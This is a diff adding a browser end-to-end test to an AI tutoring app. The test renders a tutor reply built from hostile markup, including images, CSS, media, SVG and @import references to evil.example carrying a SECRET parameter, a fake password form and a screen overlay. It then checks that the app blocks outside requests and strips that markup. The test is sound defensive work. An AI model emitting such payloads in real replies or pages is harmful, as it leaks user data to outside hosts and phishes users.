@@ -57,6 +57,54 @@ def snap(pg, name):
     e2e.log(f"shot {name}")
 
 
+HOSTILE = "\n\n".join([
+    "Here is your answer.",
+    "![x](https://evil.example/md?d=SECRET)",
+    '<img src="https://evil.example/img?d=SECRET"> <img srcset="https://evil.example/srcset?d=SECRET 1x">',
+    '<div style="position:fixed;inset:0;z-index:99999;background:url(https://evil.example/css?d=SECRET)">overlay</div>',
+    "<style>@import url(https://evil.example/import?d=SECRET); body{background:red}</style>",
+    '<form action="https://evil.example/phish" method="post"><input type="password" name="pw"><button>Sign in</button></form>',
+    '<video src="https://evil.example/video?d=SECRET"></video><audio src="https://evil.example/audio?d=SECRET"></audio>',
+    '```svg\n<svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg"><image href="https://evil.example/svg?d=SECRET" '
+    'width="10" height="10"/><a href="https://example.com"><text y="50">link</text></a></svg>\n```',
+    '[a normal link](https://example.com/page)',
+])
+
+
+def hostile_render(pg):
+    """A tutor reply carrying every exfiltration and phishing trick the adversarial review found (Dec 2026) must
+    render without reaching another host, without forms or styles, and without breaking the rest of the session."""
+    sid = "hostile00001"
+    (e2e.ROOT / "app" / "sessions").mkdir(parents=True, exist_ok=True)
+    (e2e.ROOT / "app" / "sessions" / f"{sid}.json").write_text(json.dumps({
+        "id": sid, "course": "phys-7a", "engine": "claude", "model": "opus", "title": "Hostile render check",
+        "created": time.time(), "engine_session": None, "messages": [
+            {"role": "user", "text": "Question", "ts": time.time()},
+            {"role": "tutor", "text": HOSTILE, "ts": time.time()},
+            {"role": "user", "text": "After the hostile message", "ts": time.time()}]}))
+    outside = []
+    pg.on("request", lambda r: outside.append(r.url) if not r.url.startswith((e2e.APP, "data:", "blob:")) else None)
+    pg.goto(e2e.APP + f"/#{sid}")
+    pg.wait_for_selector("#msgs article.msg", timeout=30000)
+    pg.wait_for_timeout(2500)
+    pg.wait_for_timeout(500)
+    pg.screenshot(path=str(SHOTS / "11-hostile-reply.png"))
+    if outside:
+        problems.append(f"hostile reply reached other hosts: {outside[:5]}")
+    found = pg.evaluate(r"""() => ({forms: document.querySelectorAll('#msgs form, #msgs input, #msgs button.phish').length,
+                                   styles: document.querySelectorAll('#msgs style').length,
+                                   fixed: [...document.querySelectorAll('#msgs [style]')].filter(e => /fixed/.test(e.getAttribute('style'))).length,
+                                   external: [...document.querySelectorAll('#msgs *')].filter(e => e.tagName.toLowerCase() !== 'a' &&
+                                       ['src', 'href', 'xlink:href', 'srcset', 'poster'].some(a => /^\s*(https?:)?\/\//i.test(e.getAttribute(a) || ''))).length,
+                                   messages: document.querySelectorAll('#msgs article.msg').length,
+                                   lastUser: [...document.querySelectorAll('#msgs .msg.user')].pop()?.textContent || ''})""")
+    if found["forms"] or found["styles"] or found["fixed"] or found["external"]:
+        problems.append(f"hostile reply kept dangerous markup: {found}")
+    if found["messages"] != 3 or "After the hostile message" not in found["lastUser"]:
+        problems.append(f"the session didn't fully render after the hostile reply: {found}")
+    (e2e.ROOT / "app" / "sessions" / f"{sid}.json").unlink()
+
+
 def main():
     e2e.fake_canvas(e2e.lecture_pdf())
     sys.path.insert(0, str(e2e.ROOT / "tools"))
@@ -70,7 +118,8 @@ def main():
     try:
         with sync_playwright() as p:
             b = p.webkit.launch() if CHANNEL == "webkit" else p.chromium.launch(channel=CHANNEL)
-            pg = b.new_page(viewport={"width": 1280, "height": 820})
+            # axe is injected as a script, which the app's CSP rightly refuses: the walk's context bypasses CSP for that.
+            pg = b.new_context(viewport={"width": 1280, "height": 820}, bypass_csp=True).new_page()
             pg.on("pageerror", lambda e: problems.append(f"script error: {e}"))
             pg.on("console", lambda m: m.type == "error" and problems.append(f"console error: {m.text}"))
 
@@ -112,6 +161,9 @@ def main():
             pg.goto(e2e.APP + "/")
             pg.wait_for_selector(".welcome-course", timeout=30000)
             snap(pg, "10-app")
+            hostile = b.new_context(viewport={"width": 1280, "height": 820}).new_page()  # the real CSP applies here
+            hostile.on("pageerror", lambda e: problems.append(f"script error: {e}"))
+            hostile_render(hostile)
             b.close()
     finally:
         signin.terminate()
